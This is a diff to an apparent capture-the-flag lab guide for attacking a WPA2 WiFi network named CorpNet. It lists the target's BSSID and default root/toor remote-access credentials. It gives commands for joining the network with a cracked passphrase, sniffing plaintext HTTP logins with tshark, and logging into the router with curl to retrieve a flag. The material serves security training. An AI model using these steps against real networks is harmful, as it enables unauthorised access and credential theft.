@@ -3,14 +3,22 @@
 =====================================================
 
 YOUR INTERFACES: wlan1 through wlan9 (9 interfaces)
-  - wlan0 = AP (in AP container, not visible here)
-  - wlan1-wlan9 = YOURS
+  - wlan1-wlan8 = manual use (aircrack, monitor mode, etc.)
+  - wlan9       = managed by NetworkManager (GUI WiFi icon)
+  - AP and Client are in separate containers
 
 TARGET:
   - SSID: CorpNet
+  - BSSID: dc:a6:32:f1:4e:b0
   - Security: WPA2-PSK
   - Channel: 6
   - Gateway: 10.0.0.1
+
+REMOTE ACCESS:
+  - SSH:  ssh root@172.30.0.100  (password: toor)
+  - RDP:  172.30.0.100:3389      (root / toor)
+  - Browser: Chromium (default)
+  - WiFi GUI: NetworkManager (system tray icon)
 
 =====================================================
 STEP-BY-STEP ATTACK GUIDE
@@ -67,6 +75,8 @@ STEP-BY-STEP ATTACK GUIDE
   wpa_supplicant -i wlan1 -c <(wpa_passphrase "CorpNet" "<CRACKED_PASS>") -B
   dhclient wlan1
 
+  # Or use NetworkManager GUI via RDP (click WiFi icon in system tray)
+
 --- 7. SNIFF CREDENTIALS WITH WIRESHARK ---
   # The client POSTs admin/admin to the router every 30s over HTTP
   # Capture on another monitor interface or on managed after connecting:
@@ -78,9 +88,12 @@ STEP-BY-STEP ATTACK GUIDE
   tshark -i wlan2 -Y "http.request.method == POST" -T fields \
     -e http.host -e http.request.uri -e urlencoded-form.value
 
-  # Option C: Wireshark GUI (if X11 available)
+  # Option C: Wireshark GUI (via RDP desktop)
   # Filter: http.request.method == "POST"
   # Follow HTTP stream to see username=admin&password=admin
+
+  # Option D: Chromium browser (via RDP)
+  # Open http://10.0.0.1 after connecting to the network
 
 --- 8. ACCESS THE ROUTER ---
   curl http://10.0.0.1/
@@ -90,6 +103,8 @@ STEP-BY-STEP ATTACK GUIDE
   curl -c /tmp/c -b /tmp/c -L -X POST \
     -d "username=admin&password=admin" http://10.0.0.1/login
   curl -b /tmp/c http://10.0.0.1/dashboard | grep FLAG
+
+  # Or open Chromium and browse to http://10.0.0.1
 
 =====================================================
 INTERFACE MODE SWITCHING
@@ -131,5 +146,7 @@ USEFUL COMMANDS
   macchanger -r wlanX        # randomize MAC
   tcpdump -i wlanX -w out.pcap  # raw packet capture
   tshark -i wlanX            # wireshark CLI
+  nmcli dev wifi list        # scan WiFi via NetworkManager
+  nmcli dev wifi connect CorpNet password <pass>  # connect via CLI
 
 =====================================================
